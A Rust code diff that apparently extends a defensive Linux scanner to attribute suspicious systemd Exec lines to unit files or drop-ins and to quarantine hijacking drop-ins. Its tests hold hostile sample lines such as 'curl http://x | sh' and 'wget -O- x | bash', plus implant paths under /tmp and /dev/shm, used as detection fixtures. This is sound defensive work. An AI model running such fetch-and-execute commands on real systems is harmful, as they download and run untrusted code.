@@ -5,7 +5,7 @@
 //! the ones flagged are stopped and then disabled so they do not return after
 //! a reboot.
 
-use std::path::Path;
+use std::path::{Path, PathBuf};
 use std::process::Command;
 
 use crate::core::scan::suspicious_matches;
@@ -217,11 +217,13 @@ fn extract_exec_lines(unit_content: &str) -> Vec<String> {
         .collect()
 }
 
-/// The unit file plus every drop-in (`*.service.d/*.conf`), as systemd
-/// reports them, concatenated. A drop-in can replace ExecStart of a clean
-/// vendor unit without touching the unit file.
-fn unit_text_with_dropins(name: &str, fragment: &str) -> Option<String> {
-    let mut text = crate::core::scan::read_text_lossy(Path::new(fragment))?;
+/// The unit file and every drop-in (`*.service.d/*.conf`) systemd reports
+/// for `name`, each with its text, unit file first. A drop-in can replace
+/// ExecStart of a clean vendor unit without touching the unit file, so
+/// findings and removals need to know which file a line came from.
+fn unit_sources(name: &str, fragment: &str) -> Option<Vec<(PathBuf, String)>> {
+    let text = crate::core::scan::read_text_lossy(Path::new(fragment))?;
+    let mut sources = vec![(PathBuf::from(fragment), text)];
     let out = Command::new("systemctl")
         .args(["show", "--property=DropInPaths", "--value", name])
         .output()
@@ -229,12 +231,45 @@ fn unit_text_with_dropins(name: &str, fragment: &str) -> Option<String> {
     if let Some(o) = out {
         for p in String::from_utf8_lossy(&o.stdout).split_whitespace() {
             if let Some(extra) = crate::core::scan::read_text_lossy(Path::new(p)) {
-                text.push('\n');
-                text.push_str(&extra);
+                sources.push((PathBuf::from(p), extra));
             }
         }
     }
-    Some(text)
+    Some(sources)
+}
+
+/// Every `Exec*=` value in `sources`, with the file it came from.
+fn exec_lines_by_file(sources: &[(PathBuf, String)]) -> Vec<(&Path, String)> {
+    sources
+        .iter()
+        .flat_map(|(path, text)| {
+            extract_exec_lines(text)
+                .into_iter()
+                .map(move |e| (path.as_path(), e))
+        })
+        .collect()
+}
+
+/// Where the suspicious `Exec*=` lines of a unit are: whether the unit file
+/// itself has one, and which drop-ins do (each listed once). A drop-in is
+/// only removed on its own when the unit file is clean.
+fn suspicious_exec_sources<'a>(
+    unit_file: &Path,
+    execs: &[(&'a Path, String)],
+) -> (bool, Vec<&'a Path>) {
+    let mut in_unit = false;
+    let mut dropins: Vec<&Path> = Vec::new();
+    for (file, exec) in execs {
+        if !is_suspicious_exec(exec) {
+            continue;
+        }
+        if *file == unit_file {
+            in_unit = true;
+        } else if !dropins.contains(file) {
+            dropins.push(file);
+        }
+    }
+    (in_unit, dropins)
 }
 
 /// True when something an `ExecStart=` runs lives in a temp/volatile or
@@ -293,14 +328,15 @@ fn check_suspicious_units(ctx: &DefenderContext, services: &[Service]) -> Result
             continue;
         };
         let unit_path = Path::new(&unit_path_str);
-        let Some(content) = unit_text_with_dropins(&service.name, &unit_path_str) else {
+        let Some(sources) = unit_sources(&service.name, &unit_path_str) else {
             continue;
         };
-        let execs = extract_exec_lines(&content);
+        let execs = exec_lines_by_file(&sources);
         let Some(exec_start) = execs
             .iter()
+            .map(|(_, e)| e)
             .find(|e| is_suspicious_exec(e))
-            .or_else(|| execs.first())
+            .or_else(|| execs.first().map(|(_, e)| e))
             .cloned()
         else {
             continue;
@@ -344,8 +380,22 @@ fn check_suspicious_units(ctx: &DefenderContext, services: &[Service]) -> Result
             continue;
         }
 
-        // Log the full unit file as evidence for IR.
+        // Log the full unit file, and any drop-in carrying the line, as
+        // evidence for IR.
+        let (in_unit, dropins) = suspicious_exec_sources(unit_path, &execs);
         ctx.log_evidence_file(unit_path);
+        for dropin in &dropins {
+            ctx.log_evidence_file(dropin);
+        }
+        let found_in = if in_unit {
+            unit_path_str.clone()
+        } else {
+            dropins
+                .iter()
+                .map(|d| d.display().to_string())
+                .collect::<Vec<_>>()
+                .join(" ")
+        };
 
         // Never auto-destroy a scored service's unit. A backdoored Splunkd or
         // sshd unit needs repairing, not deleting -- deleting it is a self-inflicted
@@ -364,12 +414,13 @@ fn check_suspicious_units(ctx: &DefenderContext, services: &[Service]) -> Result
                         service.name
                     ),
                     format!(
-                        "unit: {}\nexec_start: {}\nunit_path: {}\nremoved: false (scored service)",
-                        service.name, exec_start, unit_path_str
+                        "unit: {}\nexec_start: {}\nunit_path: {}\nfound_in: {}\nremoved: false (scored service)",
+                        service.name, exec_start, unit_path_str, found_in
                     ),
                 )
                 .with_path(unit_path.to_path_buf())
                 .with_context("unit_path", unit_path_str.clone())
+                .with_context("found_in", found_in.clone())
                 .with_context("exec_start", exec_start.clone())
                 .with_context("removed", "false (scored service)")
                 .with_verdict(
@@ -383,6 +434,13 @@ fn check_suspicious_units(ctx: &DefenderContext, services: &[Service]) -> Result
                     ),
                 ),
             );
+            continue;
+        }
+
+        // The unit file is clean and a drop-in hijacks it: remove the drop-in,
+        // never the unit (a clean vendor or app unit would go with it).
+        if !in_unit {
+            remove_suspicious_dropins(ctx, &service.name, &unit_path_str, &dropins, &exec_start);
             continue;
         }
 
@@ -466,18 +524,21 @@ fn check_unit_content_patterns(ctx: &DefenderContext, services: &[Service]) -> R
             continue;
         };
         let unit_path = Path::new(&unit_path_str);
-        let Some(content) = unit_text_with_dropins(&service.name, &unit_path_str) else {
+        let Some(sources) = unit_sources(&service.name, &unit_path_str) else {
             continue;
         };
 
         // Only directives count: a Description or a comment mentioning curl
-        // is not a behaviour.
-        let hits: Vec<&'static str> = content
-            .lines()
-            .map(str::trim)
-            .filter(|l| !l.starts_with('#') && !l.starts_with(';'))
-            .filter(|l| !l.starts_with("Description=") && !l.starts_with("Documentation="))
-            .flat_map(|line| suspicious_matches(line).into_iter())
+        // is not a behaviour. Hits are kept per file, so the evidence and the
+        // suggested fix point at the file that has them.
+        let per_file: Vec<(&Path, std::collections::BTreeSet<&'static str>)> = sources
+            .iter()
+            .map(|(path, text)| (path.as_path(), directive_hits(text)))
+            .filter(|(_, hits)| !hits.is_empty())
+            .collect();
+        let hits: Vec<&'static str> = per_file
+            .iter()
+            .flat_map(|(_, h)| h.iter().copied())
             .collect::<std::collections::BTreeSet<_>>()
             .into_iter()
             .collect();
@@ -489,19 +550,33 @@ fn check_unit_content_patterns(ctx: &DefenderContext, services: &[Service]) -> R
         }
 
         // Skip units already handled by check_suspicious_units (Exec path check).
-        if extract_exec_lines(&content)
+        if exec_lines_by_file(&sources)
             .iter()
-            .any(|e| is_suspicious_exec(e))
+            .any(|(_, e)| is_suspicious_exec(e))
         {
             continue;
         }
 
-        ctx.log_evidence_file(unit_path);
+        let hit_files: Vec<&Path> = per_file.iter().map(|(f, _)| *f).collect();
+        for file in &hit_files {
+            ctx.log_evidence_file(file);
+        }
+        let listed = hit_files
+            .iter()
+            .map(|f| f.display().to_string())
+            .collect::<Vec<_>>()
+            .join(" ");
+        let only_dropins = hit_files.iter().all(|f| *f != unit_path);
 
         let action = if is_scored_unit(&service.name) {
             Action::Manual(format!(
                 "SCORED SERVICE: repair {} in place, do not disable/delete it",
-                unit_path_str
+                listed
+            ))
+        } else if only_dropins {
+            Action::Manual(format!(
+                "rm {listed} && systemctl daemon-reload && systemctl try-restart {}",
+                service.name
             ))
         } else {
             Action::Manual(format!(
@@ -520,17 +595,99 @@ fn check_unit_content_patterns(ctx: &DefenderContext, services: &[Service]) -> R
                     hits.join(", ")
                 ),
                 format!(
-                    "unit: {}\nunit_path: {}\npatterns: {}",
+                    "unit: {}\nunit_path: {}\nfound_in: {}\npatterns: {}",
                     service.name,
                     unit_path_str,
+                    listed,
                     hits.join(", ")
                 ),
             )
-            .with_path(unit_path.to_path_buf())
+            .with_path(hit_files[0].to_path_buf())
+            .with_context("found_in", listed.clone())
             .with_action(action),
         );
     }
     Ok(())
+}
+
+/// Suspicious patterns on the directive lines of one unit or drop-in file.
+fn directive_hits(text: &str) -> std::collections::BTreeSet<&'static str> {
+    text.lines()
+        .map(str::trim)
+        .filter(|l| !l.starts_with('#') && !l.starts_with(';'))
+        .filter(|l| !l.starts_with("Description=") && !l.starts_with("Documentation="))
+        .flat_map(suspicious_matches)
+        .collect()
+}
+
+/// Quarantine the drop-ins that give an otherwise clean unit an `Exec*=`
+/// in a volatile path, then reload systemd and restart the service if it
+/// was running, so it runs its own unit again (a drop-in that replaced
+/// `ExecStart` leaves the implant as the main process until then). The unit
+/// file is never touched. A drop-in that is an unmodified package file is
+/// reported, not removed.
+fn remove_suspicious_dropins(
+    ctx: &DefenderContext,
+    name: &str,
+    unit_path_str: &str,
+    dropins: &[&Path],
+    exec_start: &str,
+) {
+    let verifier = crate::core::pkg::PkgVerifier::new();
+    let mut removed_any = false;
+    for dropin in dropins {
+        let packaged = verifier.is_pristine(dropin);
+        let removed = !packaged && ctx.remove_path_logged(dropin);
+        removed_any |= removed;
+        let state = if removed {
+            "drop-in removed"
+        } else if packaged {
+            "package-owned, left in place"
+        } else {
+            "could not be removed"
+        };
+        let manual = format!(
+            "rm {} && systemctl daemon-reload && systemctl try-restart {name}",
+            dropin.display()
+        );
+        ctx.emit(
+            Finding::new(
+                Severity::Critical,
+                "systemd",
+                format!(
+                    "Drop-in {} gives {name} an Exec in a temp/volatile path ({state})",
+                    dropin.display()
+                ),
+                format!(
+                    "unit: {name}\nunit_path: {unit_path_str}\ndropin: {}\nexec: {exec_start}\nremoved: {removed}",
+                    dropin.display()
+                ),
+            )
+            .with_path(dropin.to_path_buf())
+            .with_context("dropin", dropin.display().to_string())
+            .with_context("removed", removed.to_string())
+            .with_verdict(
+                if removed {
+                    Verdict::Remove
+                } else {
+                    Verdict::Investigate
+                },
+                if removed {
+                    format!(
+                        "The drop-in was quarantined, systemd reloaded and {name} restarted from \
+                         its own unit file, which was left alone."
+                    )
+                } else {
+                    format!("The unit file itself is clean. Remove the drop-in: `{manual}`.")
+                },
+            )
+            .with_action(Action::Manual(manual)),
+        );
+    }
+    if removed_any {
+        ctx.run_remediation(&["systemctl", "daemon-reload"]);
+        ctx.run_remediation(&["systemctl", "try-restart", name]);
+    }
 }
 
 #[cfg(test)]
@@ -571,6 +728,39 @@ mod tests {
             "/usr/bin/foo -c /etc/foo.conf --tmp /var/tmp/foo/"
         ));
         assert!(is_suspicious_exec("/bin/bash -c '/tmp/.x/beacon'"));
+    }
+
+    #[test]
+    fn a_dropin_exec_is_blamed_on_the_dropin_not_the_unit() {
+        let unit = PathBuf::from("/usr/lib/systemd/system/rsyslog.service");
+        let dropin = PathBuf::from("/etc/systemd/system/rsyslog.service.d/override.conf");
+        let sources = vec![
+            (
+                unit.clone(),
+                "[Service]\nExecStart=/usr/sbin/rsyslogd -n\n".to_string(),
+            ),
+            (
+                dropin.clone(),
+                "[Service]\nExecStartPre=-/tmp/.x/hook\nExecStartPre=/tmp/.x/hook2\n".to_string(),
+            ),
+        ];
+        let execs = exec_lines_by_file(&sources);
+        let (in_unit, dropins) = suspicious_exec_sources(&unit, &execs);
+        assert!(!in_unit, "the vendor unit itself is clean");
+        assert_eq!(dropins, vec![dropin.as_path()], "listed once");
+
+        // A planted unit with its own volatile ExecStart is the unit's problem.
+        let evil = PathBuf::from("/etc/systemd/system/evil.service");
+        let sources = vec![(evil.clone(), "ExecStart=/dev/shm/x\n".to_string())];
+        let (in_unit, dropins) = suspicious_exec_sources(&evil, &exec_lines_by_file(&sources));
+        assert!(in_unit && dropins.is_empty());
+    }
+
+    #[test]
+    fn content_hits_come_from_directives_only() {
+        let text = "[Unit]\nDescription=curl http://x | sh\n# wget -O- x | bash\n[Service]\nEnvironment=X=1\n";
+        assert!(directive_hits(text).is_empty());
+        assert!(!directive_hits("ExecStartPost=/bin/sh -c 'curl http://x | sh'\n").is_empty());
     }
 
     #[test]
